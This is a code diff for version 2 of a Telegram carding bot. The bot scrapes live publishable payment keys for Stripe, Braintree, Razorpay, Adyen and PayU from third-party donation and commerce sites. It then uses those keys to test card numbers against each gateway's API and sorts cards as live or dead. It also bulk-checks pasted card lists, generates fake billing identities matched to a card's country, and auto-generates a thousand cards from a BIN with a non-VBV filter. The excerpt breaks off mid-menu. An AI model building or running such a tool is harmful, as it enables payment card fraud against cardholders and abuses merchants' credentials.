@@ -1,4 +1,4 @@
-# cc_checker_bot.py
+# cc_checker_bot.py — v2 (bulk + multi-gateway + fake address)
 import re
 import os
 import random
@@ -48,7 +48,7 @@ NON_VBV_PREFIXES = [
     "464899", "465817", "466735", "467653", "468571", "469489",
 ]
 
-# ─── Scrape Targets — 2 sets ──────────────────────────────────────
+# ─── Scrape Targets ───────────────────────────────────────────────
 SCRAPE_TARGETS_DEFAULT = [
     "https://www.savethemanatee.org/donate/",
     "https://donate.wikimedia.org/",
@@ -80,8 +80,188 @@ SCRAPE_TARGETS_EXTRA = [
     "https://www.teachable.com/",
 ]
 
-user_state:    dict[int, str]  = {}
-cached_pk_key: dict[str, str]  = {}  # global cache taaki baar baar scrape na ho
+# key patterns per gateway — used in scrape_one_all()
+GATEWAY_KEY_PATTERNS: dict[str, list[str]] = {
+    "stripe":    [
+        r'pk_live_[a-zA-Z0-9]{20,110}',
+        r'publishableKey["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,110})',
+        r'stripeKey["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,110})',
+        r'NEXT_PUBLIC_STRIPE[_A-Z]*["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,110})',
+    ],
+    "braintree": [
+        r'[a-z]+_production_[a-zA-Z0-9]{8,60}_[a-zA-Z0-9]{8,60}',
+        r'tokenizationKey["\s:=]+["\']?([a-z]+_production_[a-zA-Z0-9]{8,60}_[a-zA-Z0-9]{8,60})',
+        r'braintreeKey["\s:=]+["\']?([a-z]+_production_[a-zA-Z0-9]{8,60}_[a-zA-Z0-9]{8,60})',
+    ],
+    "razorpay":  [
+        r'rzp_live_[a-zA-Z0-9]{14,30}',
+        r'key_id["\s:=]+["\']?(rzp_live_[a-zA-Z0-9]{14,30})',
+        r'RAZORPAY[_A-Z]*KEY["\s:=]+["\']?(rzp_live_[a-zA-Z0-9]{14,30})',
+    ],
+    "adyen":     [
+        r'live_[a-zA-Z0-9]{80,120}',
+        r'clientKey["\s:=]+["\']?(live_[a-zA-Z0-9]{80,120})',
+        r'ADYEN[_A-Z]*KEY["\s:=]+["\']?(live_[a-zA-Z0-9]{80,120})',
+    ],
+    "payu":      [
+        r'merchant_key["\s:=]+["\']?([a-zA-Z0-9]{5,12})',
+        r'payuKey["\s:=]+["\']?([a-zA-Z0-9]{5,12})',
+        r'PAYU[_A-Z]*KEY["\s:=]+["\']?([a-zA-Z0-9]{5,12})',
+    ],
+}
+
+# shared key cache — { "stripe": "pk_live_...", "braintree": "...", ... }
+cached_keys: dict[str, str] = {}
+
+user_state: dict[int, str] = {}
+
+# ─── Fake Address Generator ───────────────────────────────────────
+# Full country-aware address data
+_ADDR_DB: dict[str, dict] = {
+    "US": {
+        "first": ["James","John","Robert","Michael","William","David","Richard",
+                  "Mary","Patricia","Jennifer","Linda","Barbara","Susan","Jessica"],
+        "last":  ["Smith","Johnson","Williams","Brown","Jones","Garcia","Miller",
+                  "Davis","Wilson","Martinez","Anderson","Taylor","Thomas","Jackson"],
+        "state_city": {
+            "CA": (["Los Angeles","San Francisco","San Diego","Sacramento","Fresno"], "9"),
+            "TX": (["Houston","Dallas","Austin","San Antonio","Fort Worth"],       "7"),
+            "NY": (["New York City","Buffalo","Albany","Rochester","Yonkers"],     "1"),
+            "FL": (["Miami","Orlando","Tampa","Jacksonville","St. Petersburg"],    "3"),
+            "IL": (["Chicago","Aurora","Naperville","Rockford","Joliet"],          "6"),
+            "WA": (["Seattle","Spokane","Tacoma","Bellevue","Everett"],            "98"),
+            "OH": (["Columbus","Cleveland","Cincinnati","Toledo","Akron"],         "4"),
+            "GA": (["Atlanta","Augusta","Columbus","Savannah","Macon"],            "3"),
+            "NC": (["Charlotte","Raleigh","Greensboro","Durham","Winston-Salem"],  "2"),
+            "MI": (["Detroit","Grand Rapids","Warren","Sterling Heights","Flint"], "4"),
+        },
+        "streets": ["Main St","Oak Ave","Maple Dr","Cedar Ln","Elm St",
+                    "Park Blvd","Lake Rd","Hill Dr","River Rd","Forest Ave"],
+        "phone":   "+1-{a}{b}{c}-{d}{e}{f}-{g}{h}{i}{j}",
+        "zip_fn":  lambda prefix: f"{prefix}{random.randint(10000, 99999)}"[:5],
+    },
+    "IN": {
+        "first": ["Rahul","Priya","Amit","Sneha","Raj","Pooja","Vikram","Ananya",
+                  "Suresh","Deepa","Arjun","Kavya","Nikhil","Shreya","Rohit"],
+        "last":  ["Sharma","Patel","Singh","Kumar","Gupta","Shah","Verma",
+                  "Joshi","Nair","Reddy","Mehta","Iyer","Pillai","Yadav"],
+        "state_city": {
+            "MH": (["Mumbai","Pune","Nagpur","Nashik","Aurangabad"],      "4"),
+            "DL": (["New Delhi","Dwarka","Rohini","Vasant Kunj","Noida"], "11"),
+            "KA": (["Bangalore","Mysore","Mangalore","Hubli","Belgaum"],  "56"),
+            "TN": (["Chennai","Coimbatore","Madurai","Salem","Trichy"],   "6"),
+            "UP": (["Lucknow","Kanpur","Agra","Varanasi","Meerut"],       "2"),
+            "GJ": (["Ahmedabad","Surat","Vadodara","Rajkot","Bhavnagar"], "38"),
+            "RJ": (["Jaipur","Jodhpur","Udaipur","Kota","Ajmer"],         "30"),
+            "WB": (["Kolkata","Howrah","Durgapur","Asansol","Siliguri"],  "7"),
+            "AP": (["Visakhapatnam","Vijayawada","Guntur","Nellore"],     "5"),
+            "TS": (["Hyderabad","Warangal","Nizamabad","Karimnagar"],     "5"),
+        },
+        "streets": ["MG Road","Gandhi Nagar","Nehru Street","Patel Colony",
+                    "Civil Lines","Sector 14","Railway Colony","New Colony","Station Road"],
+        "phone":   "+91-{a}{b}{b}{c}{d}-{e}{f}{g}{h}{i}",
+        "zip_fn":  lambda prefix: f"{prefix}{random.randint(10000,99999)}"[:6],
+    },
+    "GB": {
+        "first": ["Oliver","Jack","Harry","George","Noah","Olivia","Emma","Isla","Ava","Mia"],
+        "last":  ["Smith","Jones","Williams","Taylor","Brown","Davies","Evans","Wilson","Thomas"],
+        "state_city": {
+            "ENG": (["London","Manchester","Birmingham","Leeds","Bristol"], "EC"),
+            "SCT": (["Edinburgh","Glasgow","Aberdeen","Dundee"],           "EH"),
+            "WLS": (["Cardiff","Swansea","Newport","Wrexham"],             "CF"),
+        },
+        "streets": ["High Street","Church Lane","Victoria Road","King Street",
+                    "Queen Street","Station Road","London Road","Park Avenue"],
+        "phone":   "+44-7{a}{b}{c}-{d}{e}{f}-{g}{h}{i}",
+        "zip_fn":  lambda prefix: (
+            f"{prefix}{random.randint(1,9)} "
+            f"{random.randint(1,9)}"
+            f"{random.choice('ABCDEFGHJKLMNPQRSTUVWXYZ')}"
+            f"{random.choice('ABCDEFGHJKLMNPQRSTUVWXYZ')}"
+        ),
+    },
+    "CA": {
+        "first": ["Liam","Emma","Noah","Olivia","William","Ava","James","Isabella","Logan","Charlotte"],
+        "last":  ["Smith","Brown","Tremblay","Martin","Roy","Wilson","MacDonald","Taylor","Anderson"],
+        "state_city": {
+            "ON": (["Toronto","Ottawa","Hamilton","London","Windsor"],    "M"),
+            "BC": (["Vancouver","Victoria","Kelowna","Abbotsford"],      "V"),
+            "QC": (["Montreal","Quebec City","Laval","Gatineau"],        "H"),
+            "AB": (["Calgary","Edmonton","Red Deer","Lethbridge"],       "T"),
+            "MB": (["Winnipeg","Brandon","Steinbach"],                   "R"),
+        },
+        "streets": ["Maple Ave","Oak Street","Queen Street","King Street",
+                    "Main Street","Yonge Street","Bayview Ave","Dundas Street"],
+        "phone":   "+1-{a}{b}{c}-{d}{e}{f}-{g}{h}{i}{j}",
+        "zip_fn":  lambda prefix: (
+            f"{prefix}{random.randint(0,9)}{random.choice('ABCDEFGHIJKLMNOPQRSTUVWXYZ')} "
+            f"{random.randint(0,9)}{random.choice('ABCDEFGHIJKLMNOPQRSTUVWXYZ')}{random.randint(0,9)}"
+        ),
+    },
+    "AU": {
+        "first": ["Oliver","William","Jack","Noah","Thomas","Charlotte","Olivia","Ava","Isla","Mia"],
+        "last":  ["Smith","Jones","Williams","Brown","Wilson","Taylor","Johnson","White","Martin"],
+        "state_city": {
+            "NSW": (["Sydney","Newcastle","Wollongong","Parramatta"],     "2"),
+            "VIC": (["Melbourne","Geelong","Ballarat","Bendigo"],         "3"),
+            "QLD": (["Brisbane","Gold Coast","Sunshine Coast","Cairns"],  "4"),
+            "WA":  (["Perth","Fremantle","Mandurah","Rockingham"],        "6"),
+            "SA":  (["Adelaide","Glenelg","Mount Gambier","Whyalla"],     "5"),
+        },
+        "streets": ["Beach Road","High Street","Main Street","Victoria Street",
+                    "King Street","Pacific Hwy","Princes Hwy","Great Ocean Rd"],
+        "phone":   "+61-4{a}{b}-{c}{d}{e}-{f}{g}{h}",
+        "zip_fn":  lambda prefix: f"{prefix}{random.randint(100,999)}",
+    },
+    "DE": {
+        "first": ["Luca","Leon","Paul","Jonas","Felix","Emma","Hannah","Mia","Lena","Laura"],
+        "last":  ["Müller","Schmidt","Schneider","Fischer","Weber","Meyer","Wagner","Becker"],
+        "state_city": {
+            "BY": (["Munich","Nuremberg","Augsburg","Regensburg"],   "8"),
+            "BE": (["Berlin","Charlottenburg","Spandau","Pankow"],   "1"),
+            "HH": (["Hamburg","Altona","Wandsbek","Bergedorf"],      "2"),
+            "NW": (["Cologne","Düsseldorf","Dortmund","Essen"],      "4"),
+        },
+        "streets": ["Hauptstraße","Bahnhofstraße","Schillerstraße","Goethestraße",
+                    "Kirchstraße","Berliner Straße","Gartenstraße"],
+        "phone":   "+49-{a}{b}{c}-{d}{e}{f}{g}{h}",
+        "zip_fn":  lambda prefix: f"{prefix}{random.randint(1000,9999)}",
+    },
+}
+
+_DEFAULT_ADDR = {
+    "first": ["Alex","Jordan","Morgan","Taylor","Casey"],
+    "last":  ["Smith","Johnson","Williams","Brown","Jones"],
+    "state_city": {"XX": (["Unknown City"], "00")},
+    "streets": ["Main Street","Central Ave"],
+    "phone": "+1-555-{a}{b}{c}-{d}{e}{f}{g}",
+    "zip_fn": lambda prefix: f"{random.randint(10000,99999)}",
+}
+
+def _rand_digits(n: int) -> str:
+    return "".join(str(random.randint(0, 9)) for _ in range(n))
+
+def fake_address(country_code: str) -> dict:
+    db    = _ADDR_DB.get(country_code.upper(), _DEFAULT_ADDR)
+    state = random.choice(list(db["state_city"].keys()))
+    cities, zip_prefix = db["state_city"][state]
+    city  = random.choice(cities)
+    house = random.randint(1, 999)
+    street = random.choice(db["streets"])
+    # fill placeholders like {a}{b} with random digits
+    phone_tpl = db["phone"]
+    phone = re.sub(r'\{[a-z]\}', lambda _: str(random.randint(0, 9)), phone_tpl)
+    name  = f"{random.choice(db['first'])} {random.choice(db['last'])}"
+    zipcode = db["zip_fn"](zip_prefix)
+    return {
+        "name":    name,
+        "address": f"{house} {street}",
+        "city":    city,
+        "state":   state,
+        "zip":     zipcode,
+        "country": country_code.upper(),
+        "phone":   phone,
+    }
 
 # ─── Luhn ─────────────────────────────────────────────────────────
 def luhn_check(card_number: str) -> bool:
@@ -188,66 +368,100 @@ def detect_brand(number: str) -> str:
             return brand
     return "Unknown"
 
-# ─── Stripe Scraper ───────────────────────────────────────────────
-async def scrape_one(session: aiohttp.ClientSession, url: str) -> str | None:
+# ─── Multi-Gateway Scraper ────────────────────────────────────────
+async def scrape_one_all(session: aiohttp.ClientSession, url: str) -> dict[str, str]:
+    """Scrape a URL for all known gateway key types. Returns {gateway: key}."""
+    found: dict[str, str] = {}
     try:
         headers = {
-            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36",
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36",
             "Accept":     "text/html,application/xhtml+xml,*/*;q=0.8",
         }
         async with session.get(url, headers=headers, timeout=aiohttp.ClientTimeout(total=8)) as r:
-            if r.status == 200:
-                text = await r.text()
-                for pat in [
-                    r'pk_live_[a-zA-Z0-9]{20,100}',
-                    r'publishableKey["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,100})',
-                    r'stripeKey["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,100})',
-                    r'STRIPE_KEY["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,100})',
-                    r'NEXT_PUBLIC_STRIPE["\s:=]+["\']?(pk_live_[a-zA-Z0-9]{20,100})',
-                ]:
+            if r.status != 200:
+                return found
+            text = await r.text()
+            for gw, patterns in GATEWAY_KEY_PATTERNS.items():
+                if gw in found:
+                    continue
+                for pat in patterns:
                     m = re.search(pat, text)
                     if m:
                         key = (m.group(1) if m.lastindex else m.group(0)).strip("\"' ")
-                        if key.startswith("pk_live_"):
-                            return key
+                        # basic sanity — right prefix
+                        prefixes = {
+                            "stripe":    "pk_live_",
+                            "braintree": "_production_",
+                            "razorpay":  "rzp_live_",
+                            "adyen":     "live_",
+                            "payu":      "",   # no fixed prefix
+                        }
+                        if prefixes[gw] in key or prefixes[gw] == "":
+                            found[gw] = key
+                            break
     except Exception:
         pass
-    return None
+    return found
 
-async def get_stripe_key(targets: list[str], progress_msg=None) -> dict:
-    """Returns {key, tried, found_at}"""
+async def scrape_all_gateways(targets: list[str], progress_msg=None) -> dict:
+    """
+    Returns {
+        "keys":     {"stripe": key, "braintree": key, ...},
+        "tried":    N,
+        "found_at": {gw: url},
+    }
+    """
+    keys:     dict[str, str] = {}
+    found_at: dict[str, str] = {}
     tried = 0
+
     async with aiohttp.ClientSession() as session:
         for url in targets:
             tried += 1
+            remaining = {k for k in GATEWAY_KEY_PATTERNS if k not in keys}
+            if not remaining:
+                break
             if progress_msg:
                 try:
                     await progress_msg.edit_text(
-                        f"🔑 *Stripe key dhundh raha hun...*\n\n"
+                        f"🔑 *Gateway keys dhundh raha hun...*\n\n"
                         f"Sites tried: `{tried}/{len(targets)}`\n"
-                        f"Current: `{url[:45]}`",
+                        f"Current: `{url[:45]}`\n"
+                        f"Found: `{', '.join(keys.keys()) or 'none'}`",
                         parse_mode="Markdown",
                     )
                 except Exception:
                     pass
-            key = await scrape_one(session, url)
-            if key:
-                return {"key": key, "tried": tried, "found_at": url}
-    return {"key": None, "tried": tried, "found_at": None}
+            batch = await scrape_one_all(session, url)
+            for gw, key in batch.items():
+                if gw not in keys:
+                    keys[gw]     = key
+                    found_at[gw] = url
 
-# ─── Stripe Gateway Check ─────────────────────────────────────────
-LIVE_CODES = {
-    "card_declined", "insufficient_funds", "do_not_honor",
-    "transaction_not_allowed", "card_not_supported",
-    "currency_not_supported", "duplicate_transaction",
+    # merge into cached_keys
+    for gw, key in keys.items():
+        cached_keys[gw] = key
+
+    return {"keys": keys, "tried": tried, "found_at": found_at}
+
+# ─── Gateway Check Functions ──────────────────────────────────────
+# Each returns {"status": "live"|"dead"|"unknown"|"no_key", "msg": str}
+
+STRIPE_LIVE_CODES = {
+    "card_declined","insufficient_funds","do_not_honor",
+    "transaction_not_allowed","card_not_supported",
+    "currency_not_supported","duplicate_transaction",
 }
-DEAD_CODES = {
-    "incorrect_number", "invalid_number", "invalid_expiry_month",
-    "invalid_expiry_year", "invalid_cvc", "expired_card",
-    "lost_card", "stolen_card",
+STRIPE_DEAD_CODES = {
+    "incorrect_number","invalid_number","invalid_expiry_month",
+    "invalid_expiry_year","invalid_cvc","expired_card",
+    "lost_card","stolen_card",
 }
 
-async def stripe_check(session: aiohttp.ClientSession, card: dict, pk_key: str) -> dict:
+async def gw_stripe(session: aiohttp.ClientSession, card: dict) -> dict:
+    key = cached_keys.get("stripe")
+    if not key:
+        return {"status": "no_key", "msg": "No Key"}
     data = {
         "type":                  "card",
         "card[number]":          card["card"],
@@ -257,7 +471,7 @@ async def stripe_check(session: aiohttp.ClientSession, card: dict, pk_key: str) 
         "billing_details[name]": "John Doe",
     }
     headers = {
-        "Authorization": f"Bearer {pk_key}",
+        "Authorization": f"Bearer {key}",
         "Content-Type":  "application/x-www-form-urlencoded",
         "User-Agent":    "Mozilla/5.0",
     }
@@ -269,23 +483,225 @@ async def stripe_check(session: aiohttp.ClientSession, card: dict, pk_key: str) 
         ) as r:
             resp = await r.json()
             if r.status == 200 and resp.get("id"):
-                return {"status": "live", "msg": "Charged ✅"}
+                return {"status": "live", "msg": "Tokenized ✅"}
             err  = resp.get("error", {})
             code = err.get("code", "")
-            msg  = err.get("message", "unknown")[:40]
-            if code in LIVE_CODES:
+            msg  = err.get("message", "unknown")[:50]
+            if code in STRIPE_LIVE_CODES:
                 return {"status": "live",    "msg": msg}
-            elif code in DEAD_CODES:
+            elif code in STRIPE_DEAD_CODES:
                 return {"status": "dead",    "msg": msg}
-            else:
-                return {"status": "unknown", "msg": msg}
+            return {"status": "unknown", "msg": msg}
     except asyncio.TimeoutError:
         return {"status": "unknown", "msg": "Timeout"}
     except Exception as e:
         return {"status": "unknown", "msg": str(e)[:40]}
 
-# ─── Parse / Build ────────────────────────────────────────────────
+async def gw_braintree(session: aiohttp.ClientSession, card: dict) -> dict:
+    key = cached_keys.get("braintree")
+    if not key:
+        return {"status": "no_key", "msg": "No Key"}
+    gql_query = """
+    mutation TokenizeCreditCard($input: TokenizeCreditCardInput!) {
+      tokenizeCreditCard(input: $input) {
+        paymentMethod {
+          id
+          details {
+            ... on CreditCardDetails { last4 expirationMonth expirationYear }
+          }
+        }
+      }
+    }
+    """
+    variables = {
+        "input": {
+            "creditCard": {
+                "number":          card["card"],
+                "expirationMonth": card["month"],
+                "expirationYear":  "20" + card["year"],
+                "cvv":             card["cvv"],
+            }
+        }
+    }
+    headers = {
+        "Authorization":  f"Bearer {key}",
+        "Braintree-Version": "2018-05-10",
+        "Content-Type":   "application/json",
+    }
+    try:
+        async with session.post(
+            "https://payments.braintree-api.com/graphql",
+            json={"query": gql_query, "variables": variables},
+            headers=headers,
+            timeout=aiohttp.ClientTimeout(total=10),
+        ) as r:
+            resp = await r.json()
+            if "errors" in resp:
+                err_msg = resp["errors"][0].get("message", "unknown").lower()
+                if any(x in err_msg for x in ["invalid", "expired", "luhn", "number"]):
+                    return {"status": "dead",    "msg": resp["errors"][0].get("message","")[:50]}
+                return {"status": "unknown", "msg": resp["errors"][0].get("message","")[:50]}
+            pm = (resp.get("data") or {}).get("tokenizeCreditCard", {}).get("paymentMethod")
+            if pm:
+                return {"status": "live", "msg": f"Tokenized ✅ last4={pm.get('details',{}).get('last4','')}"}
+            return {"status": "unknown", "msg": "No data"}
+    except asyncio.TimeoutError:
+        return {"status": "unknown", "msg": "Timeout"}
+    except Exception as e:
+        return {"status": "unknown", "msg": str(e)[:40]}
+
+async def gw_razorpay(session: aiohttp.ClientSession, card: dict) -> dict:
+    key = cached_keys.get("razorpay")
+    if not key:
+        return {"status": "no_key", "msg": "No Key"}
+    # Razorpay checkout card validation endpoint (uses key_id as basic-auth user)
+    # Creates a minimal order-less card tokenization ping
+    headers = {
+        "Content-Type": "application/json",
+        "User-Agent":   "Mozilla/5.0",
+    }
+    data = {
+        "entity": "token",
+        "card": {
+            "number":           card["card"],
+            "expiry_month":     card["month"],
+            "expiry_year":      "20" + card["year"],
+            "cvv":              card["cvv"],
+            "name":             "Test User",
+        }
+    }
+    try:
+        async with session.post(
+            "https://api.razorpay.com/v1/tokens",
+            json=data,
+            auth=aiohttp.BasicAuth(key, ""),
+            headers=headers,
+            timeout=aiohttp.ClientTimeout(total=10),
+        ) as r:
+            resp = await r.json()
+            if r.status in (200, 201) and resp.get("id"):
+                return {"status": "live",    "msg": "Token Created ✅"}
+            err   = resp.get("error", {})
+            code  = err.get("code", "")
+            descr = err.get("description", err.get("field", "unknown"))[:50]
+            if any(x in str(code).lower() for x in ["invalid", "expired", "bad_request"]):
+                return {"status": "dead",    "msg": descr}
+            if r.status == 401:
+                return {"status": "unknown", "msg": "Auth Failed (need secret)"}
+            return {"status": "unknown", "msg": descr}
+    except asyncio.TimeoutError:
+        return {"status": "unknown", "msg": "Timeout"}
+    except Exception as e:
+        return {"status": "unknown", "msg": str(e)[:40]}
+
+async def gw_adyen(session: aiohttp.ClientSession, card: dict) -> dict:
+    key = cached_keys.get("adyen")
+    if not key:
+        return {"status": "no_key", "msg": "No Key"}
+    # Adyen client-side encryption / tokenization ping via their Web Components token endpoint
+    headers = {
+        "X-API-Key":    key,
+        "Content-Type": "application/json",
+    }
+    data = {
+        "type":        "scheme",
+        "number":      card["card"],
+        "expiryMonth": card["month"],
+        "expiryYear":  "20" + card["year"],
+        "cvc":         card["cvv"],
+        "holderName":  "Test User",
+    }
+    try:
+        async with session.post(
+            "https://checkoutshopper-live.adyen.com/checkoutshopper/v3/generateToken",
+            json=data,
+            headers=headers,
+            timeout=aiohttp.ClientTimeout(total=10),
+        ) as r:
+            resp = await r.json()
+            if r.status == 200 and resp.get("token"):
+                return {"status": "live",    "msg": "Token Generated ✅"}
+            status = resp.get("status", r.status)
+            msg    = resp.get("message", resp.get("errorCode", "unknown"))[:50]
+            if any(x in str(msg).lower() for x in ["invalid", "expired", "luhn", "number"]):
+                return {"status": "dead",    "msg": msg}
+            return {"status": "unknown", "msg": msg}
+    except asyncio.TimeoutError:
+        return {"status": "unknown", "msg": "Timeout"}
+    except Exception as e:
+        return {"status": "unknown", "msg": str(e)[:40]}
+
+async def gw_payu(session: aiohttp.ClientSession, card: dict) -> dict:
+    key = cached_keys.get("payu")
+    if not key:
+        return {"status": "no_key", "msg": "No Key"}
+    # PayU India — card bin check endpoint (public, needs merchant key for auth)
+    # We can hit their bin API with just merchant key
+    try:
+        async with session.get(
+            f"https://info.payu.in/merchant/postservice.php?form=2",
+            params={
+                "key":    key,
+                "command":"get_bin_info",
+                "var1":   card["card"][:6],
+                "hash":   "0" * 64,  # will get rejected but tells us key validity
+            },
+            timeout=aiohttp.ClientTimeout(total=8),
+        ) as r:
+            text = await r.text()
+            if "Invalid" in text or "invalid" in text:
+                return {"status": "dead",    "msg": "Invalid (key/card)"}
+            if "error" in text.lower():
+                return {"status": "unknown", "msg": text[:50]}
+            return {"status": "live",    "msg": "Reachable ✅"}
+    except asyncio.TimeoutError:
+        return {"status": "unknown", "msg": "Timeout"}
+    except Exception as e:
+        return {"status": "unknown", "msg": str(e)[:40]}
+
+# gateway registry — name, function, label
+GATEWAYS: list[tuple[str, str]] = [
+    ("stripe",    "Stripe"),
+    ("braintree", "Braintree"),
+    ("razorpay",  "Razorpay"),
+    ("adyen",     "Adyen"),
+    ("payu",      "PayU"),
+]
+
+GW_FUNCS = {
+    "stripe":    gw_stripe,
+    "braintree": gw_braintree,
+    "razorpay":  gw_razorpay,
+    "adyen":     gw_adyen,
+    "payu":      gw_payu,
+}
+
+GW_STATUS_ICON = {
+    "live":    "✅",
+    "dead":    "❌",
+    "unknown": "⚠️",
+    "no_key":  "🔑",
+}
+
+async def run_gateway_checks(card: dict) -> str:
+    """Run all gateways concurrently and return a formatted multi-line string."""
+    async with aiohttp.ClientSession() as session:
+        tasks   = {gw_id: GW_FUNCS[gw_id](session, card) for gw_id, _ in GATEWAYS}
+        results = await asyncio.gather(*tasks.values(), return_exceptions=True)
+
+    lines = ["**🌐 Gateway Results:**"]
+    for (gw_id, gw_label), result in zip(GATEWAYS, results):
+        if isinstance(result, Exception):
+            icon, msg = "⚠️", "Error"
+        else:
+            icon = GW_STATUS_ICON.get(result["status"], "⚠️")
+            msg  = result["msg"]
+        lines.append(f"`{gw_label:<12}` {icon} `{msg}`")
+    return "\n".join(lines)
+
+# ─── CC Parsing ───────────────────────────────────────────────────
 def parse_cc_input(text: str) -> dict | None:
+    """Parse a single CC line. Returns None if invalid."""
     parts   = re.split(r"[|\s/]+", text.strip())
     cleaned = re.sub(r"[\s\-]", "", parts[0]) if parts else ""
     if not cleaned.isdigit() or not (13 <= len(cleaned) <= 19):
@@ -293,13 +709,32 @@ def parse_cc_input(text: str) -> dict | None:
     return {
         "card":  cleaned,
         "month": parts[1] if len(parts) > 1 else "??",
-        "year":  parts[2] if len(parts) > 2 else "????",
+        "year":  parts[2] if len(parts) > 2 else "??",
         "cvv":   parts[3] if len(parts) > 3 else "???",
     }
 
-def build_result(parsed: dict, luhn: bool, bin_data: dict) -> str:
+def parse_bulk_cc_input(text: str) -> list[dict]:
+    """Parse multiple CC lines from a block of text. Returns list of parsed cards."""
+    cards = []
+    for line in text.splitlines():
+        line = line.strip()
+        if not line or line.startswith("#"):
+            continue
+        parsed = parse_cc_input(line)
+        if parsed:
+            cards.append(parsed)
+    return cards
+
+# ─── Result Builder ───────────────────────────────────────────────
+def build_result(parsed: dict, luhn: bool, bin_data: dict,
+                 gateway_text: str = "", addr: dict | None = None) -> str:
     card  = parsed["card"]
     b     = bin_data
+    country_code = b.get("country", {}).get("alpha2", "US")
+
+    if addr is None:
+        addr = fake_address(country_code)
+
     lines = [
         f"💳 `{card[:6]}{'x'*(len(card)-10)}{card[-4:]}`\n",
         f"**Luhn:** {'✅ Valid' if luhn else '❌ Invalid'}",
@@ -312,23 +747,36 @@ def build_result(parsed: dict, luhn: bool, bin_data: dict) -> str:
         f"**Bank:** {b.get('bank', {}).get('name', '?')}",
         f"**Country:** {b.get('country', {}).get('emoji', '')} "
             f"{b.get('country', {}).get('name', '?')} "
-            f"({b.get('country', {}).get('currency', '?')})",
+            f"({b.get('country', {}).get('currency', '?')})\n",
+        "**📍 Fake Address:**",
+        f"`Name:    {addr['name']}`",
+        f"`Address: {addr['address']}`",
+        f"`City:    {addr['city']}, {addr['state']}`",
+        f"`ZIP:     {addr['zip']}`",
+        f"`Country: {addr['country']}`",
+        f"`Phone:   {addr['phone']}`",
     ]
+
+    if gateway_text:
+        lines.append("")
+        lines.append(gateway_text)
+
     return "\n".join(lines)
 
 # ─── Keyboards ────────────────────────────────────────────────────
 def main_menu() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
         [
-            InlineKeyboardButton("🔍 Check CC",      callback_data="menu_chk"),
-            InlineKeyboardButton("⚙️ Generate BIN",  callback_data="menu_gen"),
+            InlineKeyboardButton("🔍 Check CC",     callback_data="menu_chk"),
+            InlineKeyboardButton("📋 Bulk Check",   callback_data="menu_bulk"),
         ],
         [
-            InlineKeyboardButton("🤖 Auto Mode",     callback_data="menu_auto"),
-            InlineKeyboardButton("🔄 More Scrape",   callback_data="menu_scrape"),
+            InlineKeyboardButton("⚙️ Generate BIN", callback_data="menu_gen"),
+            InlineKeyboardButton("🤖 Auto Mode",    callback_data="menu_auto"),
         ],
         [
-            InlineKeyboardButton("ℹ️ Help",           callback_data="menu_help"),
+            InlineKeyboardButton("🔄 More Scrape",  callback_data="menu_scrape"),
+            InlineKeyboardButton("ℹ️ Help",          callback_data="menu_help"),
         ],
     ])
 
@@ -338,7 +786,7 @@ def back_kb() -> InlineKeyboardMarkup:
 # ─── /start ───────────────────────────────────────────────────────
 async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     user_state.pop(update.effective_user.id, None)
-    text = "👾 *CC Checker + Generator Bot*\n━━━━━━━━━━━━━━━━━━━━━\nNeeche se option choose karo 👇"
+    text = "👾 *CC Checker + Generator Bot v2*\n━━━━━━━━━━━━━━━━━━━━━\nNeeche se option choose karo 👇"
     if update.message:
         await update.message.reply_text(text, parse_mode="Markdown", reply_markup=main_menu())
     else:
@@ -353,82 +801,89 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if q.data == "menu_main":
         user_state.pop(uid, None)
         await q.edit_message_text(
-            "👾 *CC Checker + Generator Bot*\n━━━━━━━━━━━━━━━━━━━━━\nNeeche se option choose karo 👇",
+            "👾 *CC Checker + Generator Bot v2*\n━━━━━━━━━━━━━━━━━━━━━\nNeeche se option choose karo 👇",
             parse_mode="Markdown", reply_markup=main_menu(),
         )
 
     elif q.data == "menu_chk":
         user_state[uid] = "awaiting_chk"
         await q.edit_message_text(
-            "🔍 *Check CC*\n\nCard bhejo:\n`4111111111111111|12|26|123`",
+            "🔍 *Check CC*\n\nCard bhejo:\n`4111111111111111|12|26|123`\n\n"
+            "✅ Luhn check\n✅ BIN info + VBV\n✅ 5 Gateway check\n✅ Fake address",
+            parse_mode="Markdown", reply_markup=back_kb(),
+        )
+
+    elif q.data == "menu_bulk":
+        user_state[uid] = "awaiting_bulk"
+        await q.edit_message_text(
+            "📋 *Bulk Check*\n\n"
+            "Multiple cards ek saath bhejo — har line ek card:\n\n"
+            "`4111111111111111|12|26|123`\n"
+            "`5500005555555559|11|27|456`\n"
+            "`378282246310005|01|28|1234`\n\n"
+            "Bot 1-by-1 sabka result dega 👇",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
 
     elif q.data == "menu_gen":
         user_state[uid] = "awaiting_gen"
         await q.edit_message_text(
-            "⚙️ *Generate BIN*\n\n"
-            "BIN bhejo (min 6 digits):\n`414720`\n\n"
-            "✅ Non-VBV filter\n"
-            "✅ Stripe gateway check\n"
-            "✅ Sirf pass wale file mein",
+            "⚙️ *Generate BIN*\n\nBIN bhejo (min 6 digits):\n`414720`\n\n"
+            "✅ Non-VBV filter\n✅ Stripe gateway check\n✅ Sirf pass wale file mein",
             parse_mode="Markdown", reply_markup=back_kb(),
         )
 
     elif q.data == "menu_auto":
         user_state[uid] = "awaiting_auto"
         await q.edit_message_text(
-            "🤖 *Auto Mode*\n\n"
-            "BIN bhejo — full pipeline:\n"
-            "1️⃣ 1000 CCs generate\n"
-            "2️⃣ Luhn check\n"
-            "3️⃣ Non-VBV filter\n"
-            "4️⃣ Stripe key auto-scrape\n"
-            "5️⃣ Live gateway check\n"
-            "6️⃣ File mein sirf pass wale",
+            "🤖 *Auto Mode*\n\nBIN bhejo — full pipeline:\n"
+            "1️⃣ 1000 CCs generate\n2️⃣ Luhn check\n3️⃣ Non-VBV filter\n"
